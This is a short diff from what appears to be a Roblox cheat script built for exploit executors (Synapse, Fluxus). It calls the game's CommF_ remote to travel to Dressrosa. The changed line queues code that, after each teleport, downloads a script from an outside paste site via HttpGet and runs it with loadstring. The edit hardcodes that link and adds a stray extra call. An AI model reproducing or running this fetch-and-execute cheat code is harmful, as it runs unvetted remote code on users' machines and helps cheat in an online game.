@@ -31,7 +31,7 @@ task.spawn(function()
 	else
 		local qtp = queue_on_teleport or (syn and syn.queue_on_teleport) or (fluxus and fluxus.queue_on_teleport)
 		if qtp then
-			qtp('repeat task.wait() until game:IsLoaded() task.wait(2) loadstring(game:HttpGet("' .. URL .. '"))()')
+			qtp('repeat task.wait() until game:IsLoaded() task.wait(2) loadstring(game:HttpGet("https://paste.fe4r.click/raw/d6c20675-54f0-4774-8067-fa922a0732e0"))()()')
 		end
 
 		ReplicatedStorage.Remotes.CommF_:InvokeServer("TravelDressrosa")
